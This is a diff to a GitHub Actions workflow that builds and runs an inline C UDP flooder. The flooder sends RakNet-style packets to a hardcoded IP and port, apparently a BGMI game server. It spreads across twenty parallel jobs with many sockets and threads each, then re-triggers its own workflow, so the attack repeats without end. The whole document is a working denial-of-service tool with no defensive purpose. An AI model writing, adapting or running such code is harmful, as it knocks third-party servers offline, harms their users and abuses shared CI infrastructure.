@@ -6,38 +6,164 @@ permissions:
   actions: write
   contents: read
 
-concurrency:
-  group: bgmi
-  cancel-in-progress: false
-
 jobs:
-  gen:
-    runs-on: ubuntu-latest
-    outputs:
-      ids: ${{ steps.g.outputs.ids }}
-    steps:
-      - id: g
-        run: echo "ids=$(python3 -c 'import json;print(json.dumps(list(range(1,31))))')" >> $GITHUB_OUTPUT
-
   fire:
-    needs: gen
     runs-on: ubuntu-latest
     timeout-minutes: 10
     strategy:
       fail-fast: false
       max-parallel: 20
       matrix:
-        id: ${{ fromJSON(needs.gen.outputs.ids) }}
+        id: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
-      - uses: actions/checkout@v3
+      - run: sudo sysctl -w net.core.wmem_max=134217728
       - run: |
-          sudo sysctl -w net.core.wmem_max=134217728
-          sudo sysctl -w net.core.rmem_max=134217728
-          sudo sysctl -w net.ipv4.udp_mem="102400 873800 134217728"
-      - run: python3 bgmi.py
+          cat > bgmi.c <<'C'
+          #define _GNU_SOURCE
+          #include <stdio.h>
+          #include <stdlib.h>
+          #include <string.h>
+          #include <unistd.h>
+          #include <time.h>
+          #include <fcntl.h>
+          #include <arpa/inet.h>
+          #include <sys/socket.h>
+          #include <pthread.h>
+          #include <sched.h>
+
+          #define DEST_IP      "34.0.15.248"
+          #define DEST_PORT    13162
+          #define THREADS      4
+          #define PORTS        220
+          #define BASE_PORT    20000
+          #define BATCH        32
+          #define PKTS         4096
+          #define DURATION     7
+          #define MTU          1400
+
+          static unsigned char pkts[PKTS][MTU];
+          static int pkt_len[PKTS];
+          static struct sockaddr_in dst;
+          static volatile unsigned long total = 0;
+
+          static const unsigned char MAGIC[16] = {
+            0x00,0xff,0xff,0x00,0xfe,0xfe,0xfe,0xfe,
+            0xfd,0xfd,0xfd,0xfd,0x12,0x34,0x56,0x78
+          };
+
+          static void build(void) {
+            unsigned int seed = 0x9e3779b9u;
+            for (int i = 0; i < PKTS; i++) {
+              unsigned int r = rand_r(&seed) % 100;
+              if (r < 60) {
+                int m = (r < 20) ? MTU : ((r < 45) ? 1200 : 576);
+                unsigned char *p = pkts[i];
+                int o = 0;
+                p[o++] = 0x05;
+                memcpy(p + o, MAGIC, 16); o += 16;
+                p[o++] = 0x0b;
+                memset(p + o, 0, m - o);
+                pkt_len[i] = m;
+              } else if (r < 90) {
+                unsigned char *p = pkts[i];
+                int o = 0;
+                p[o++] = 0x07;
+                memcpy(p + o, MAGIC, 16); o += 16;
+                p[o++] = 0x04;
+                inet_pton(AF_INET, DEST_IP, p + o); o += 4;
+                *(unsigned short *)(p + o) = htons(DEST_PORT); o += 2;
+                *(unsigned short *)(p + o) = htons(MTU); o += 2;
+                for (int k = 0; k < 8; k++) p[o++] = rand_r(&seed) & 0xff;
+                pkt_len[i] = o;
+              } else {
+                unsigned char *p = pkts[i];
+                int o = 0;
+                p[o++] = 0x01;
+                for (int k = 0; k < 8; k++) p[o++] = rand_r(&seed) & 0xff;
+                memcpy(p + o, MAGIC, 16); o += 16;
+                for (int k = 0; k < 8; k++) p[o++] = rand_r(&seed) & 0xff;
+                pkt_len[i] = o;
+              }
+            }
+          }
+
+          static void *run(void *arg) {
+            long t = (long)arg;
+            cpu_set_t set;
+            CPU_ZERO(&set);
+            CPU_SET(t % THREADS, &set);
+            pthread_setaffinity_np(pthread_self(), sizeof(set), &set);
+
+            int fds[PORTS];
+            int nfds = 0;
+            for (int i = 0; i < PORTS; i++) {
+              int fd = socket(AF_INET, SOCK_DGRAM, 0);
+              if (fd < 0) continue;
+              int snd = 8 * 1024 * 1024;
+              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
+              setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &(int){1}, sizeof(int));
+              struct sockaddr_in src = {0};
+              src.sin_family = AF_INET;
+              src.sin_port = htons(BASE_PORT + t * PORTS + i);
+              if (bind(fd, (struct sockaddr *)&src, sizeof(src)) != 0) {
+                src.sin_port = 0;
+                bind(fd, (struct sockaddr *)&src, sizeof(src));
+              }
+              fcntl(fd, F_SETFL, O_NONBLOCK);
+              fds[nfds++] = fd;
+            }
+
+            struct mmsghdr mmsg[BATCH];
+            struct iovec iov[BATCH];
+            time_t end = time(NULL) + DURATION;
+            unsigned int idx = (unsigned int)t * 131;
+            unsigned long local = 0;
+
+            while (time(NULL) < end) {
+              for (int s = 0; s < nfds; s++) {
+                for (int b = 0; b < BATCH; b++) {
+                  idx = (idx + 1) % PKTS;
+                  iov[b].iov_base = pkts[idx];
+                  iov[b].iov_len  = pkt_len[idx];
+                  mmsg[b].msg_hdr.msg_iov     = &iov[b];
+                  mmsg[b].msg_hdr.msg_iovlen  = 1;
+                  mmsg[b].msg_hdr.msg_name    = &dst;
+                  mmsg[b].msg_hdr.msg_namelen = sizeof(dst);
+                  mmsg[b].msg_hdr.msg_control = NULL;
+                  mmsg[b].msg_hdr.msg_controllen = 0;
+                  mmsg[b].msg_hdr.msg_flags   = 0;
+                }
+                int r = sendmmsg(fds[s], mmsg, BATCH, 0);
+                if (r > 0) local += r;
+              }
+            }
+
+            __sync_fetch_and_add(&total, local);
+            return NULL;
+          }
+
+          int main(void) {
+            memset(&dst, 0, sizeof(dst));
+            dst.sin_family = AF_INET;
+            dst.sin_port = htons(DEST_PORT);
+            inet_pton(AF_INET, DEST_IP, &dst.sin_addr);
+
+            build();
+
+            pthread_t th[THREADS];
+            for (long i = 0; i < THREADS; i++)
+              pthread_create(&th[i], NULL, run, (void *)i);
+            for (int i = 0; i < THREADS; i++)
+              pthread_join(th[i], NULL);
+
+            printf("[*] done — %lu pkts\n", total);
+            return 0;
+          }
+          C
+          gcc -O2 -pthread -o bgmi bgmi.c && ./bgmi
       - if: matrix.id == 1
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          sleep 3
+          sleep 2
           gh workflow run run.yml --ref ${{ github.ref_name }}
